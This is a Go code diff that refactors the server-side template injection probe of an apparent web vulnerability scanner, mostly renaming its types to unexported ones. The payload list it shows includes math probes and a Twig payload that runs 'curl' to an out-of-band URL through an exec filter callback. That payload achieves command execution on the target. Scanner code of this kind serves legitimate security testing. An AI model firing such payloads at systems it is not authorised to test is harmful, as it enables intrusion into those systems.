@@ -7,26 +7,25 @@ import (
 	"net/url"
 	"strings"
 	"sync/atomic"
-	"time"
 )
 
-type SSTIPayloadType string
+type sstiPayloadType string
 
 const (
-	SSTIMath SSTIPayloadType = "math"
-	SSTIOOB  SSTIPayloadType = "oob"
+	SSTIMath sstiPayloadType = "math"
+	SSTIOOB  sstiPayloadType = "oob"
 )
 
-type SSTIPayload struct {
-	Type     SSTIPayloadType
+type sstiPayload struct {
+	Type     sstiPayloadType
 	Value    string
 	Expected string
 	OOBID    string
 }
 
-type SSTIValidator struct{}
+type sstiValidator struct{}
 
-func (v *SSTIValidator) IsVulnerable(body string, payload SSTIPayload, oobHits []OOBHit) bool {
+func (v *sstiValidator) IsVulnerable(body string, payload sstiPayload, oobHits []OOBHit) bool {
 	if payload.Type == SSTIMath {
 		// Vulnerable if body contains the evaluated math result, but NOT the literal template string
 		if strings.Contains(body, payload.Expected) && !strings.Contains(body, payload.Value) {
@@ -39,33 +38,27 @@ func (v *SSTIValidator) IsVulnerable(body string, payload SSTIPayload, oobHits [
 	return false
 }
 
-type ServerSideTemplateInjectionSstiResult = ProbeResult
 
-// ServerSideTemplateInjectionSsti executes the server_side_template_injection_ssti security technique.
-type ServerSideTemplateInjectionSsti struct {
+// serverSideTemplateInjectionSsti executes the server_side_template_injection_ssti security technique.
+type serverSideTemplateInjectionSsti struct {
 	BaseModule
-	Target  string
-	results []ServerSideTemplateInjectionSstiResult
+	results []ProbeResult
 	OOB     *OOBManager
 
 	attemptedProbes int64
 	failedProbes    int64
 }
 
-// NewServerSideTemplateInjectionSsti creates a new instance.
-func NewServerSideTemplateInjectionSsti(target string) *ServerSideTemplateInjectionSsti {
-	return &ServerSideTemplateInjectionSsti{
-		BaseModule: BaseModule{
-			Client:     NewHTTPClient(10 * time.Second),
-			MaxThreads: 5,
-		},
-		Target: EnsureHTTPPrefix(target),
+// newServerSideTemplateInjectionSsti creates a new instance.
+func newServerSideTemplateInjectionSsti(target string) *serverSideTemplateInjectionSsti {
+	return &serverSideTemplateInjectionSsti{
+		BaseModule: newProbeBase(5, target),
 	}
 }
 
-func (m *ServerSideTemplateInjectionSsti) Execute(ctx context.Context) ([]ServerSideTemplateInjectionSstiResult, error) {
+func (m *serverSideTemplateInjectionSsti) Execute(ctx context.Context) ([]ProbeResult, error) {
 	m.Mu.Lock()
-	m.results = make([]ServerSideTemplateInjectionSstiResult, 0)
+	m.results = make([]ProbeResult, 0)
 	atomic.StoreInt64(&m.attemptedProbes, 0)
 	atomic.StoreInt64(&m.failedProbes, 0)
 	m.Mu.Unlock()
@@ -98,7 +91,7 @@ func (m *ServerSideTemplateInjectionSsti) Execute(ctx context.Context) ([]Server
 		vectors = append(vectors, InputVector{Type: VectorQueryParam, Key: "template", Value: ""})
 	}
 
-	var payloads []SSTIPayload
+	var payloads []sstiPayload
 	mathPayloads := []struct{ val, expected string }{
 		{"{{4444*4444}}", "19749136"},
 		{"${4444*4444}", "19749136"},
@@ -107,7 +100,7 @@ func (m *ServerSideTemplateInjectionSsti) Execute(ctx context.Context) ([]Server
 		{"*{4444*4444}", "19749136"},
 	}
 	for _, p := range mathPayloads {
-		payloads = append(payloads, SSTIPayload{Type: SSTIMath, Value: p.val, Expected: p.expected})
+		payloads = append(payloads, sstiPayload{Type: SSTIMath, Value: p.val, Expected: p.expected})
 	}
 
 	if m.OOB != nil {
@@ -119,13 +112,13 @@ func (m *ServerSideTemplateInjectionSsti) Execute(ctx context.Context) ([]Server
 			"{{_self.env.registerUndefinedFilterCallback(\"exec\")}}{{_self.env.getFilter(\"curl %%OOB_URL%%\")}}",
 		}
 		for _, p := range oobPayloads {
-			payloads = append(payloads, SSTIPayload{Type: SSTIOOB, Value: p})
+			payloads = append(payloads, sstiPayload{Type: SSTIOOB, Value: p})
 		}
 	}
 
 	type job struct {
 		vector  InputVector
-		payload SSTIPayload
+		payload sstiPayload
 	}
 
 	jobs := make([]job, 0, len(vectors)*len(payloads))
@@ -135,7 +128,7 @@ func (m *ServerSideTemplateInjectionSsti) Execute(ctx context.Context) ([]Server
 		}
 	}
 
-	validator := &SSTIValidator{}
+	validator := &sstiValidator{}
 
 	err = runPool(ctx, m.MaxThreads, jobs, func(j job) {
 		m.testVector(ctx, parsedURL, j.vector, j.payload, validator)
@@ -150,7 +143,7 @@ func (m *ServerSideTemplateInjectionSsti) Execute(ctx context.Context) ([]Server
 // appendInconclusiveIfAllProbesFailed emits an inconclusive summary row when
 // every probe ended in a transport/build failure, so an unreachable target is
 // never reported as a clean scan.
-func (m *ServerSideTemplateInjectionSsti) appendInconclusiveIfAllProbesFailed() {
+func (m *serverSideTemplateInjectionSsti) appendInconclusiveIfAllProbesFailed() {
 	m.Mu.Lock()
 	defer m.Mu.Unlock()
 	if m.results == nil || len(m.results) > 0 {
@@ -161,7 +154,7 @@ func (m *ServerSideTemplateInjectionSsti) appendInconclusiveIfAllProbesFailed() 
 		atomic.LoadInt64(&m.attemptedProbes), atomic.LoadInt64(&m.failedProbes))
 }
 
-func (m *ServerSideTemplateInjectionSsti) testVector(ctx context.Context, u *url.URL, vector InputVector, payload SSTIPayload, validator *SSTIValidator) {
+func (m *serverSideTemplateInjectionSsti) testVector(ctx context.Context, u *url.URL, vector InputVector, payload sstiPayload, validator *sstiValidator) {
 	atomic.AddInt64(&m.attemptedProbes, 1)
 
 	var req *http.Request
@@ -269,7 +262,7 @@ func (m *ServerSideTemplateInjectionSsti) testVector(ctx context.Context, u *url
 		}
 		detail := formatEvidenceDetail(EvidenceConfirmed, summary)
 		m.RecordFullPoC(detail, GenerateCurlCommand(req, nil), bodyStr, resp.StatusCode)
-		m.results = append(m.results, ServerSideTemplateInjectionSstiResult{
+		m.results = append(m.results, ProbeResult{
 			Target: m.Target,
 			Status: statusFromEvidence(EvidenceConfirmed, false),
 			Detail: detail,
@@ -284,7 +277,7 @@ func init() {
 		target := PayloadString(payload, "url", "")
 		onLog(fmt.Sprintf("Starting ServerSideTemplateInjectionSsti on: %s", target))
 
-		tester := NewServerSideTemplateInjectionSsti(target)
+		tester := newServerSideTemplateInjectionSsti(target)
 		tester.SetThreads(PayloadInt(payload, "threads", 5))
 
 		// Initialize OOB Manager for SSTI
